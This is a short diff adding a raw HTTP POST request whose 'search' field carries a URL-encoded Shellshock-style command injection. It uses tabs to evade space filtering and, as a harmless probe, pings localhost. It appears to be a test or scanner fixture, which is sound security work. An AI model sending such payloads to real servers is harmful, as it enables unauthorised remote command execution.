@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 48
+Connection: close
+
+search=()%09{%09:;};%09ping%09-c%091%09127.0.0.1
